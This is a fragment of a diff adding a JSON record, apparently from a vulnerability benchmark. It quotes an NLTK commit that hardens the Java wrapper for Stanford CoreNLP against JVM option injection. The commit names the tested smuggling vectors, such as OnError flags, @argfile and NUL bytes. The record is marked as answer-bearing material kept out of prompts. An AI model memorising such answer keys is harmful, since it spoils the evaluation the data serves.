(OpenJDK) and real Stanford CoreNLP\n4.5.10: every CoreNLP annotator -- tokenize, ssplit, pos, lemma, ner, regexner,\nconstituency parse, depparse, sentiment, natlog, openie, quote, coref, kbp and\nfull-JSON output -- runs through the validated java() with only -mx, and the\n-XX:ParallelGCThreads GC flag runs via the escape hatch. Plus a unit battery\n(OnError/OnOutOfMemoryError, -D properties, @argfile, -jar, --module-path,\n--add-modules with bad values, whitespace/control/NUL smuggling, non-string\ninputs) and legit-flag round-trips. 47 tests pass.\n\nReported-by: arpitjain099 <<email>>\nCo-authored-by: arpitjain099 <<email>>",
+      "url": "https://github.com/nltk/nltk/commit/8fa9650b6009aacfdebbc33d2a08d32c0858ea6c"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T23:38:53+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
